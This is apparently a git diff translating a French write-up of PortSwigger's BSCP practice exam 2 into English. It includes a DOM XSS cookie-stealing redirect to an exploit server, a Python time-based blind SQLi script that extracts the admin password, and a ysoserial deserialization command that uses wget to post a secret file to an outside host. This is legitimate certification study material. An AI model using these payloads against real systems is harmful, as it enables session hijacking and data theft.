@@ -1,18 +1,37 @@
 ---
-icon: bug
+description: >-
+  BSCP Practice Exam 2 Writeup notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
+icon: shield
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Examen blanc n° 2
+# BSCP Practice Exam 2 Writeup
 
 {% embed url="https://portswigger.net/web-security/certification/practice-exam#ready-to-take-a-practice-exam" %}
 
 ## Stage 1: Initial Access (DOM XSS & Cookie Stealing)
 
-Vecteur : Injection de JavaScript dans le DOM via un paramètre de recherche (`find`). Défi : Présence de filtres/WAF limitant l'utilisation de certains caractères.
+Vector: Inject JavaScript into DOM via a search parameter (`find`). Challenge: Presence of filters/WAF limiting the use of certain characters.
 
-#### 1. Analyse et Bypass
+#### 1. Analysis and Bypass
 
-Après plusieurs tests pour échapper à la structure JSON/JavaScript existante :
+After several tests to escape the existing JSON/JavaScript structure:
 
 ```javascript
 "};alert`1`//
@@ -20,9 +39,9 @@ Après plusieurs tests pour échapper à la structure JSON/JavaScript existante 
 "-alert`1`-"
 ```
 
-#### 2. Payload d'exfiltration
+#### 2. Payload D'exfiltration
 
-Le but est de rediriger l'administrateur vers notre serveur d'exploit en lui faisant porter son cookie de session.
+The goal is to redirect the administrator to our exploit server by having it carry its session cookie.
 
 Payload de redirection : `"};location='https://[EXPLOIT-SERVER]/log?c='+document.cookie;//`
 
@@ -32,7 +51,7 @@ Payload de redirection : `"};location='https://[EXPLOIT-SERVER]/log?c='+document
 ```
 {% endcode %}
 
-Exploit final (à délivrer via le serveur d'exploit) :
+Final Exploit (to be delivered via the exploit server):
 
 ```javascript
 <script>
@@ -42,17 +61,17 @@ Exploit final (à délivrer via le serveur d'exploit) :
 
 ## Stage 2: Privilege Escalation (SQLi Time-based)
 
-Vecteur : Injection SQL dans le paramètre `order` de la recherche filtrée. Base de données : PostgreSQL.
+Vector: Inject SQL in the `order` parameter of the filtered search. Database: PostgreSQL.
 
-#### 1. Validation de l'injection
+#### 1. Validation De L'injection
 
-On confirme l'injection avec une condition simple qui ne casse pas le tri : `ASC,(CASE WHEN (1=1) THEN 1 ELSE 2 END)`
+The injection is confirmed with a simple condition that does not break the sorting: `ASC,(CASE WHEN (1=1) THEN 1 ELSE 2 END)`
 
-#### 2. Automatisation de l'extraction (Blind SQLi)
+#### 2. Automatisation De L'extraction (Blind SQLi)
 
-Puisque l'application ne renvoie pas d'erreur directe avec le contenu, on utilise une attaque par temps (Time-based).
+Since the application does not return a direct error with the content, one uses a time-based attack.
 
-Logique du Payload : Le script vérifie caractère par caractère le mot de passe de `administrator`. Si le caractère est correct, la base de données attend 3 secondes (`pg_sleep(3)`).
+Payload Logic: The script checks the `administrator` password by character. If the character is correct, the database waits 3 seconds (`pg_sleep(3)`).
 
 Script Python d'extraction :
 
@@ -69,12 +88,12 @@ for i in range(1, 21):
     for char in charset:
         # Payload PostgreSQL Time-based
         payload = f"ASC,(SELECT CASE WHEN (SUBSTRING((SELECT password FROM users WHERE username='administrator'),{i},1)='{char}') THEN (SELECT 1 FROM pg_sleep(3)) ELSE 1 END)"
-        
+
         params = {"find": "", "organize": "5", "order": payload}
-        
+
         start = time.time()
         requests.get(url, params=params, cookies=cookies)
-        
+
         if (time.time() - start) >= 2.8:
             password += char
             print(f"[+] Lettre {i}: {char} -> {password}")
@@ -83,11 +102,11 @@ for i in range(1, 21):
 
 ## Stage 3: File System Access (Java Deserialization)
 
-Objectif : Lire le fichier `/home/carlos/secret` via une désérialisation non sécurisée.
+Purpose: Read the `/home/carlos/secret` file via unsecured deserialization.
 
-#### 1. Analyse du Cookie
+#### 1. Cookie Analysis
 
-Le cookie `admin-prefs` contient un objet Java sérialisé, compressé en Gzip et encodé en Base64.
+The `admin-prefs` cookie contains a serialized Java object, compressed in Gzip and encoded in Base64.
 
 {% code overflow="wrap" %}
 ```bash
@@ -95,11 +114,11 @@ Cookie: admin-prefs=H4sIAAAAAAAA%2fzWPPU7DQBCFF0RSQcMJpkOi2PTQEH4iCkcKClJEOV6Pk8
 ```
 {% endcode %}
 
-#### 2. Génération du Payload (Ysoserial)
+#### 2. Generation of Payload (Yesserial)
 
-Dans ce second examen, la bibliothèque vulnérable identifiée est CommonsCollections7.
+In this second review, the identified vulnerable library is CommonsCollections7.
 
-Commande de génération :
+Generation control:
 
 {% code overflow="wrap" %}
 ```bash
@@ -107,8 +126,8 @@ CommonsCollections7 '/usr/bin/wget --post-file /home/carlos/secret https://kpd4q
 ```
 {% endcode %}
 
-#### 3. Exécution
+#### 3. Implementation
 
-Procédure : Compresser le binaire en Gzip -> Encoder en Base64 -> Remplacer la valeur dans le cookie `admin-prefs`.
+Procedure: Compress binary to Gzip -> Encode Base64 -> Replace value in `admin-prefs` cookie.
 
 <figure><img src="../.gitbook/assets/image (3137).png" alt=""><figcaption></figcaption></figure>
